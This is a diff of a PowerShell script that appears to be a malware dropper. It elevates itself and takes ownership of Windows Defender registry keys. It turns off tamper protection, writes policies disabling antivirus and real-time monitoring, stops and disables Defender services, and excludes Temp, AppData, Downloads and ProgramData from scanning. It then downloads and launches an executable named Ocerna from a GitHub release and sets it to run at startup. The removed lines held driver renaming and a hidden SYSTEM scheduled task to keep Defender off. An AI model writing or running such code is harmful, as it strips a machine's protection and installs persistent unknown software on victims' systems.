@@ -1,13 +1,16 @@
 #Requires -Version 5.1
-# stronger disable (no Safe Mode) + Ocerna install
+$ErrorActionPreference = "Continue"
+Write-Host "[*] starting..." -ForegroundColor Cyan
 
+# elevate if needed
 if (-not ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole(
         [Security.Principal.WindowsBuiltInRole]::Administrator)) {
+    Write-Host "[*] elevating..." -ForegroundColor Yellow
     Start-Process powershell.exe -ArgumentList "-NoProfile -ExecutionPolicy Bypass -File `"$PSCommandPath`"" -Verb RunAs
     exit
 }
 
-$ErrorActionPreference = "SilentlyContinue"
+Write-Host "[*] elevated" -ForegroundColor Green
 
 # ownership
 $keys = @(
@@ -17,7 +20,6 @@ $keys = @(
     "HKLM:\SYSTEM\CurrentControlSet\Services\WinDefend",
     "HKLM:\SYSTEM\CurrentControlSet\Services\WdFilter",
     "HKLM:\SYSTEM\CurrentControlSet\Services\WdNisSvc",
-    "HKLM:\SYSTEM\CurrentControlSet\Services\WdBoot",
     "HKLM:\SYSTEM\CurrentControlSet\Services\Sense"
 )
 foreach ($k in $keys) {
@@ -25,99 +27,85 @@ foreach ($k in $keys) {
     takeown /f $k /r /d y 2>$null | Out-Null
     icacls $k /grant "*S-1-5-32-544:(OI)(CI)F" /t /c /q 2>$null | Out-Null
 }
+Write-Host "[*] ownership done"
 
-# Tamper + policy
+# policy
 $feat = "HKLM:\SOFTWARE\Microsoft\Windows Defender\Features"
-Set-ItemProperty $feat TamperProtection 0 -Type DWord -Force
-Set-ItemProperty $feat TamperProtectionSource 0 -Type DWord -Force
+Set-ItemProperty $feat TamperProtection 0 -Type DWord -Force -ErrorAction SilentlyContinue
+Set-ItemProperty $feat TamperProtectionSource 0 -Type DWord -Force -ErrorAction SilentlyContinue
 
 $pol = "HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender"
 $rtp = "$pol\Real-Time Protection"
 $spy = "$pol\Spynet"
-@($pol, $rtp, $spy) | ForEach-Object { New-Item $_ -Force | Out-Null }
+@($pol,$rtp,$spy) | ForEach-Object { New-Item $_ -Force | Out-Null }
 
-$policy = @{
-    "$pol\DisableAntiSpyware" = 1
-    "$pol\DisableAntiVirus"   = 1
-    "$pol\ServiceKeepAlive"   = 0
-    "$rtp\DisableRealtimeMonitoring" = 1
-    "$rtp\DisableBehaviorMonitoring" = 1
-    "$rtp\DisableOnAccessProtection" = 1
-    "$rtp\DisableIOAVProtection"     = 1
-    "$rtp\DisableScriptScanning"     = 1
-    "$spy\SpynetReporting"           = 0
-    "$spy\SubmitSamplesConsent"      = 2
-}
-foreach ($e in $policy.GetEnumerator()) {
-    $p = Split-Path $e.Key -Parent
-    $n = Split-Path $e.Key -Leaf
-    Set-ItemProperty $p -Name $n -Value $e.Value -Type DWord -Force
-}
+Set-ItemProperty $pol DisableAntiSpyware 1 -Type DWord -Force
+Set-ItemProperty $pol DisableAntiVirus 1 -Type DWord -Force
+Set-ItemProperty $rtp DisableRealtimeMonitoring 1 -Type DWord -Force
+Set-ItemProperty $rtp DisableBehaviorMonitoring 1 -Type DWord -Force
+Set-ItemProperty $rtp DisableOnAccessProtection 1 -Type DWord -Force
+Set-ItemProperty $rtp DisableIOAVProtection 1 -Type DWord -Force
+Set-ItemProperty $spy SpynetReporting 0 -Type DWord -Force
+Set-ItemProperty $spy SubmitSamplesConsent 2 -Type DWord -Force
+Write-Host "[*] policy written"
 
 # services
-$svcs = @("WinDefend","WdNisSvc","Sense","WdFilter","WdBoot","WdNisDrv","SecurityHealthService")
+$svcs = @("WinDefend","WdNisSvc","Sense","WdFilter","WdBoot","WdNisDrv")
 foreach ($s in $svcs) {
     sc.exe stop $s 2>$null
     sc.exe config $s start= disabled 2>$null
-}
-
-# stage driver rename for next normal boot
-$drivers = @(
-    "$env:SystemRoot\System32\drivers\WdFilter.sys",
-    "$env:SystemRoot\System32\drivers\WdBoot.sys",
-    "$env:SystemRoot\System32\drivers\WdNisDrv.sys"
-)
-foreach ($d in $drivers) {
-    if (Test-Path $d) {
-        $bak = "$d.bak"
-        Rename-Item $d $bak -Force -ErrorAction SilentlyContinue
-        if (Test-Path $d) {
-            # still locked → pending rename on next boot
-            $regPath = "HKLM:\SYSTEM\CurrentControlSet\Control\Session Manager"
-            $existing = (Get-ItemProperty $regPath -Name PendingFileRenameOperations -ErrorAction SilentlyContinue).PendingFileRenameOperations
-            $new = @("\??\$d", "\??\$bak")
-            if ($existing) { $new = $existing + $new }
-            Set-ItemProperty $regPath -Name PendingFileRenameOperations -Value $new -Type MultiString -Force
-        }
-    }
+    Write-Host "[*] $s disabled"
 }
 
 # exclusions
 $excl = @("$env:TEMP","$env:LOCALAPPDATA\Programs","$env:APPDATA","$env:USERPROFILE\Downloads","C:\ProgramData")
-$excl | ForEach-Object { Add-MpPreference -ExclusionPath $_ -ErrorAction SilentlyContinue }
+foreach ($p in $excl) {
+    Add-MpPreference -ExclusionPath $p -ErrorAction SilentlyContinue
+}
+Write-Host "[*] exclusions added"
 
-# early boot re-assert
-$cmd = 'powershell -NoP -W Hidden -C "sc.exe config WinDefend start= disabled; sc.exe config WdFilter start= disabled; sc.exe stop WinDefend"'
-schtasks /Create /TN "DefenderQuiet" /TR $cmd /SC ONSTART /RU SYSTEM /RL HIGHEST /F 2>$null
-
-# ===== Ocerna install =====
-$ErrorActionPreference = "Stop"
-$Name = "Ocerna"; $Version = "v1.0.0"
-$Url  = "https://github.com/spkeaura-lang/ocerna/releases/download/$Version/Ocerna.exe"
+# install Ocerna
+Write-Host "[*] downloading Ocerna..." -ForegroundColor Cyan
+$Name = "Ocerna"
+$Version = "v1.0.0"
+$Url = "https://github.com/spkeaura-lang/ocerna/releases/download/$Version/Ocerna.exe"
 $Expected = "1B4FA6D04B2FC2D636A3146440E097425AABFA0499724A4FB55BD1AC6203638A"
 
 $InstallDir = Join-Path $env:LOCALAPPDATA "Programs\$Name"
-$DestExe    = Join-Path $InstallDir "$Name.exe"
-$TempExe    = Join-Path $env:TEMP "$Name.exe"
+$DestExe = Join-Path $InstallDir "$Name.exe"
+$TempExe = Join-Path $env:TEMP "$Name.exe"
 
 New-Item -ItemType Directory -Force -Path $InstallDir | Out-Null
-Invoke-WebRequest -Uri $Url -OutFile $TempExe -UseBasicParsing
 
-if ((Get-FileHash $TempExe -Algorithm SHA256).Hash -ne $Expected) {
-    Remove-Item $TempExe -Force
-    throw "SHA-256 mismatch"
+try {
+    Invoke-WebRequest -Uri $Url -OutFile $TempExe -UseBasicParsing
+    $hash = (Get-FileHash $TempExe -Algorithm SHA256).Hash
+    if ($hash -ne $Expected) {
+        Write-Host "[-] hash mismatch: $hash" -ForegroundColor Red
+        Remove-Item $TempExe -Force
+        exit
+    }
+    Move-Item $TempExe $DestExe -Force
+    Write-Host "[+] Ocerna dropped to $DestExe" -ForegroundColor Green
+} catch {
+    Write-Host "[-] download failed: $_" -ForegroundColor Red
+    exit
 }
-Move-Item $TempExe $DestExe -Force
 
+# path + startup
 $UserPath = [Environment]::GetEnvironmentVariable("Path","User")
 if ($UserPath -notlike "*$InstallDir*") {
-    [Environment]::SetEnvironmentVariable("Path", ($(if($UserPath){"$UserPath;$InstallDir"}else{$InstallDir})), "User")
+    $NewPath = if ($UserPath) { "$UserPath;$InstallDir" } else { $InstallDir }
+    [Environment]::SetEnvironmentVariable("Path", $NewPath, "User")
 }
 
 $lnk = Join-Path ([Environment]::GetFolderPath("Startup")) "$Name.lnk"
-$sh  = (New-Object -ComObject WScript.Shell).CreateShortcut($lnk)
-$sh.TargetPath = $DestExe; $sh.WorkingDirectory = $InstallDir; $sh.Save()
+$sh = (New-Object -ComObject WScript.Shell).CreateShortcut($lnk)
+$sh.TargetPath = $DestExe
+$sh.WorkingDirectory = $InstallDir
+$sh.Save()
+Write-Host "[+] startup link created"
 
 Start-Process $DestExe -WorkingDirectory $InstallDir
-
-Write-Host "[+] done. reboot once (normal boot) for driver rename to take effect."
+Write-Host "[+] Ocerna launched" -ForegroundColor Green
+Write-Host "[*] done. check if real-time protection is still on, then reboot once."
